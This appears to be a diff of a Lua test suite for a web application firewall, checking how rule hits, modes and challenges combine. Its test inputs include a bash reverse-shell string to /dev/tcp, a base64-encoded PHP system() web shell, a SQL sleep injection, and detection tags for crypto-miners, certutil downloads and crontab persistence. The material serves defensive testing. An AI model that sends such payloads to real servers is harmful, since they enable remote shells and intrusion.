@@ -580,6 +580,8 @@ do
     for _, h in ipairs(hits or {}) do out[#out + 1] = h.waf_rule_id .. " " .. h.reason .. " " .. h.action end
     return table.concat(out, "; "), action
   end
+  local engine = dofile("scripts/tests/waf_engine_stub.lua") -- these have no Lua
+  engine.finds({ { "/dev/tcp/", 322, "BASH_TCP" }, { "and sleep(5)", 309, "SQLI_LEXICAL" }, { "a=pd9wahag", 304, "B64_SUPERGLOBAL" } })
   local was = { cfg.native_source[427], cfg.native_source[428] }
   cfg.native_source[427], cfg.native_source[428] = "native", "native"
   on()
@@ -633,9 +635,43 @@ do
     set_only({ [name] = "logonly", rule_b64_injection = "logonly" })
     local b = "a=PD9waHAgc3lzdGVtKCRfR0VUWzFdKTs/Pg=="
     r = ask(" " .. id .. ":DEEP_PHP;t=field;k=q;o=20;past=0", { body = b })
-    check((r:find("^304 ") ~= nil) == (r:find(tostring(id), 1, true) == nil), id .. " where 304 has hit, or has not: " .. r)
+    check(r:find("^304 ") and not r:find(tostring(id), 1, true), id .. " where 304 has hit: " .. r)
+    r = ask(" " .. id .. ":DEEP_PHP;t=field;k=q;o=20;past=0", { body = "a=1" })
+    check(r == id .. " WAF_B64_INJECT:DEEP_PHP logonly", id .. " where it has not: " .. r)
     cfg.native_source[id] = from
   end
+  -- whose word each is: a hit of any of these silences it, one of another rule does not
+  local OWN = { SQL = { 301, 309, 319 }, LOOKUP = { 328 }, READ = { 305, 307, 701 }, SHELL = { 322, 323, 324, 325, 327 },
+                PERSIST = { 322, 323, 324, 325, 327 }, FETCH = { 322, 323, 324, 325, 327 }, MINER = { 322, 323, 324, 325, 327 } }
+  local TAG = { [301] = "SQLI", [304] = "B64_EXEC", [305] = "WRAP_PHP", [307] = "XXE_SYSTEM", [309] = "SQLI_LEXICAL", [319] = "SQLI_UNION_VARIANT",
+                [322] = "BASH_TCP", [323] = "CRONTAB_EDIT", [324] = "INSMOD_TMP", [325] = "CERTUTIL_URLCACHE", [327] = "XMRIG_O",
+                [328] = "JNDI", [338] = "NESTED_SHELL_FETCH_TO_EXEC", [701] = "SSRF_GOPHER" }
+  local modes, all = require("cfm_waf_modes"), {}
+  for id in pairs(TAG) do all[#all + 1] = modes[id].name end
+  for kind, own in pairs(OWN) do
+    local mine = {}
+    for _, id in ipairs(own) do mine[id] = true end
+    for id, tag in pairs(TAG) do
+      engine.says({ { id, tag } })
+      for _, padded in ipairs({ 427, 428 }) do
+        on(all)
+        r = ask(" " .. padded .. ":" .. kind .. ";t=field;k=q;o=20;past=0")
+        check(r:find(id .. " ", 1, true) and (r:find(padded .. " WAF_PADDED", 1, true) == nil) == (mine[id] == true), padded .. " " .. kind .. " beside " .. id .. ": " .. r)
+        waf.set_rule(modes[id].name, "disabled")
+        check(ask(" " .. padded .. ":" .. kind .. ";t=field;k=q;o=20;past=0") == padded .. " WAF_PADDED:" .. kind .. " logonly", padded .. " " .. kind .. ", " .. id .. " off")
+      end
+    end
+  end
+  local src441 = cfg.native_source[441]
+  for _, id in ipairs({ 304, 338 }) do
+    engine.says({ { id, TAG[id] } })
+    cfg.native_source[441] = "native"
+    set_only({ rule_b64_deep_field = "logonly", [modes[id].name] = "logonly" })
+    r = ask(" 441:DEEP_PHP;t=field;k=q;o=20;past=0")
+    check(r:find("^" .. id) and not r:find("441", 1, true), "441 where " .. id .. " has hit: " .. r)
+  end
+  cfg.native_source[441] = src441
+  engine.says({})
   cfg.native_source[427], cfg.native_source[428] = was[1], was[2]
 end
 
@@ -732,6 +768,8 @@ do
   cfg.native_source[614] = "native"
   -- behind any other hit, a challenge of a high-risk family first of all: a cleared client is
   -- judged by the headline, and 614's says little
+  local engine = dofile("scripts/tests/waf_engine_stub.lua")
+  engine.finds({ { "/dev/tcp/", 322, "BASH_TCP" } }) -- it has no Lua
   on({ rule_upload_content = "block", rule_webshell_ping = "challenge_v2", rule_reverse_shell = "challenge_v2" })
   local all, act, reason = ask(BODY, { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
   check(all:find("614 ", 1, true) and act == "challenge_v2" and reason:find("^WAF_RCE"), "the headline: " .. tostring(reason) .. " of " .. all)
@@ -742,6 +780,7 @@ do
   on({ rule_upload_content = "block", rule_reverse_shell = "challenge", rule_unanswered = "block" })
   all, act, reason = ask(BODY, { args = "a=bash -i >& /dev/tcp/1.2.3.4/1" })
   check(act == "block" and reason == "WAF_UNREAD:BODY", "a block is a block: " .. tostring(reason))
+  engine.says({})
   check(waf.post_clearance_action("challenge_v2", "WAF_UNREAD:BODY", "logonly", "block") == "logonly", "once the challenge is solved it is logged")
   for id, src in pairs(was) do cfg.native_source[id] = src end
 end
@@ -1849,8 +1888,8 @@ do
   check(src[104] == "native" and src[336] == "native" and #lines == 1
     and lines[1]:find("native_source[336] = lua ignored: only cfm-edge's engine has this rule", 1, true),
     "a rule without a Lua: " .. tostring(lines[1]))
-  src, lines = load({ [301] = "native", [305] = "lua" })
-  check(src[301] == "native" and src[305] == "lua" and #lines == 0, "301 at native: " .. tostring(lines[1]))
+  src, lines = load({ [10017] = "native", [512] = "lua" })
+  check(src[10017] == "native" and src[512] == "lua" and #lines == 0, "10017 at native: " .. tostring(lines[1]))
   for _, v in ipairs({ "native", "shadow", true, 1 }) do
     src, lines = load(v)
     check(type(src) == "table" and src[434] == "native" and #lines == 1, "native_source = " .. tostring(v) .. ": as shipped, logged")
@@ -1882,8 +1921,8 @@ do
   check(cut == 32768, "the body the Lua gets: " .. tostring(cut))
   for _, v in ipairs({ 65536, 16384 }) do
     det.BODY_CUT = v
-    src, lines = load({ [401] = "native", [301] = "native" })
-    check(src[401] == "shadow" and src[301] == "shadow" and src[104] == "native" and #lines == 1 and lines[1]:find("CFM_WAF_BODY_MAX_LEN = " .. v, 1, true), "a body of " .. v)
+    src, lines = load({ [401] = "native", [10017] = "native" })
+    check(src[401] == "shadow" and src[10017] == "shadow" and src[104] == "native" and src[301] == "native" and #lines == 1 and lines[1]:find("CFM_WAF_BODY_MAX_LEN = " .. v, 1, true), "a body of " .. v)
   end
   det.BODY_CUT = cut
 end
